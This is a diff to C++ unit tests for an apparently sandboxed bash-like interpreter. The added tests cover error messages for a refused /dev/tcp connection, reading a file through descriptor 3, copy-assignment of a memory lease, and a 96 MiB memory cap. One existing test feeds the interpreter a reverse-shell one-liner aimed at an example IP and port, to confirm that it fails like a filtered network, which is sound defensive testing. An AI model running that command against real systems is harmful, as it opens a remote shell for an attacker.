@@ -153,7 +153,28 @@ TEST(Interpreter, ReverseShellRedirectionsFailLikeAFilteredNetwork) {
     auto sh = make();
     const auto result = sh.execute("bash -i >& /dev/tcp/198.51.100.7/4444 0>&1; echo $?");
     EXPECT_EQ("1\n", result.output);
-    EXPECT_NE(std::string::npos, result.error.find("Connection refused"));
+    // M75: bash reports a refused /dev/tcp connection twice, the failed
+    // connect and then the redirect itself, so this shell does too.
+    EXPECT_NE(std::string::npos, result.error.find("connect: Connection refused"));
+    EXPECT_NE(std::string::npos,
+              result.error.find("/dev/tcp/198.51.100.7/4444: Connection refused"));
+}
+
+// M75: 3<file opens the file on descriptor 3, which read -u 3 then reads,
+// whether the redirect is on the command or made permanent with exec.
+TEST(Interpreter, ExplicitDescriptorReadsAFile) {
+    auto sh = make();
+    (void)sh.execute("printf 'first\\nsecond\\n' > /tmp/fd3");
+    const auto on_command = sh.execute("read -u 3 one 3</tmp/fd3; echo \"$one\"");
+    EXPECT_EQ("first\n", on_command.output);
+    EXPECT_EQ("", on_command.error);
+    const auto permanent =
+        sh.execute("exec 3</tmp/fd3; read -u 3 one; read -u 3 two; echo \"$one/$two\"");
+    EXPECT_EQ("first/second\n", permanent.output);
+    EXPECT_EQ("", permanent.error);
+    const auto missing = sh.execute("exec 3</tmp/nope; echo $?");
+    EXPECT_EQ("1\n", missing.output);
+    EXPECT_NE(std::string::npos, missing.error.find("No such file or directory"));
 }
 
 TEST(Interpreter, CommandPathsWork) {
@@ -323,6 +344,57 @@ TEST(Interpreter, SessionsReturnTheirMemory) {
         EXPECT_GT(MemoryLease::in_use(), before);
     }
     EXPECT_EQ(before, MemoryLease::in_use());
+}
+
+// A copied lease starts empty: the bytes the original holds stay the
+// original's to give back, so a copy-assigned session cannot double-charge
+// or double-free them.
+TEST(Interpreter, ALeaseCopyAssignmentStartsEmpty) {
+    const std::size_t before = MemoryLease::in_use();
+    MemoryLease original;
+    ASSERT_TRUE(original.grow(1024));
+    EXPECT_EQ(before + 1024, MemoryLease::in_use());
+    const MemoryLease copy(original);
+    EXPECT_EQ(0U, copy.held());
+    EXPECT_EQ(before + 1024, MemoryLease::in_use());
+    MemoryLease assigned;
+    ASSERT_TRUE(assigned.grow(512));
+    EXPECT_EQ(before + 1536, MemoryLease::in_use());
+    assigned = original;
+    EXPECT_EQ(0U, assigned.held());
+    EXPECT_EQ(before + 1024, MemoryLease::in_use());
+    EXPECT_EQ(1024U, original.held());
+    // Self-assignment keeps what is held. Through a reference, because
+    // clang rejects a literal `x = x` with -Wself-assign-overloaded.
+    const MemoryLease& assigned_alias = assigned;
+    assigned = assigned_alias;
+    EXPECT_EQ(0U, assigned.held());
+    const MemoryLease& original_alias = original;
+    original = original_alias;
+    EXPECT_EQ(1024U, original.held());
+    EXPECT_EQ(before + 1024, MemoryLease::in_use());
+}
+
+// The process-wide budget is 96 MiB: a lease may grow to exactly that, and
+// one byte more is refused with nothing charged.
+TEST(Interpreter, TheProcessMemoryBudgetIs96MiB) {
+    const std::size_t before = MemoryLease::in_use();
+    const std::size_t cap = arapuca::limits::kMaxShellMemoryProcess;
+    MemoryLease lease;
+    EXPECT_FALSE(lease.grow(cap + 1));
+    EXPECT_EQ(0U, lease.held());
+    EXPECT_EQ(before, MemoryLease::in_use());
+    ASSERT_TRUE(lease.grow(cap - before));
+    EXPECT_EQ(cap, MemoryLease::in_use());
+    EXPECT_FALSE(lease.grow(1));
+    EXPECT_EQ(cap, MemoryLease::in_use());
+    EXPECT_FALSE(lease.resize(cap + 1));
+    EXPECT_EQ(cap, MemoryLease::in_use());
+    // Giving bytes back makes room again.
+    ASSERT_TRUE(lease.resize(1024));
+    EXPECT_EQ(before + 1024, MemoryLease::in_use());
+    ASSERT_TRUE(lease.grow(cap - before - 1024));
+    EXPECT_EQ(cap, MemoryLease::in_use());
 }
 
 TEST(Interpreter, HostileInputsDoNotCrash) {
